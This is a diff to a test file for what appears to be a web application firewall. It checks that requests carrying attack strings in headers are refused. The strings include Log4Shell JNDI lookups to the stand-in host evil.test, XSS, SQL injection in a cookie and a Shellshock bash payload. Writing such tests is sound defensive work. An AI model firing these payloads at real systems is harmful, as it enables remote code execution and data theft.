@@ -39,8 +39,12 @@ const attacks = [
 ];
 for (const path of attacks) assert.equal((await ask(path)).status, 403, path);
 assert.equal((await ask('/', { headers: { 'user-agent': 'sqlmap/1.8' } })).status, 403, 'scanner');
+// An address without parameters skips some rules, but not when a header is unusual.
+const hidden = [{ 'user-agent': '${jndi:ldap://evil.test/a}' }, { 'x-api-version': '${jndi:ldap://evil.test/a}' }, { referer: 'https://a.test/<script>alert(1)</script>' }, { cookie: "id=1' UNION SELECT password FROM users--" }, { 'user-agent': '() { :; }; /bin/bash -c id' }];
+for (const headers of hidden) for (const path of ['/', '/api/v1/labs']) assert.equal((await ask(path, { headers })).status, 403, JSON.stringify(headers));
+assert.equal((await ask('/', { headers: { 'user-agent': '${jndi:ldap://evil.test/a}', referer: 'https://onenetlab.com/' } })).status, 403, 'one ordinary header does not vouch for another');
 assert.equal((await json('/api/v1/auth/login', { email: "a' OR 1=1 UNION SELECT * FROM users --", password: 'x' })).status, 403, 'SQL in a sign-in form');
-console.log(`${attacks.length + 2} attacks refused.`);
+console.log(`${attacks.length + 3 + 2 * hidden.length} attacks refused.`);
 
 // Lessons are full of things that look like attacks. They pass.
 const ios = "conf t\nip access-list extended WEB\n permit tcp any host 10.0.0.1 eq www\nend\ncopy running-config tftp://10.0.0.9/../r1.cfg";
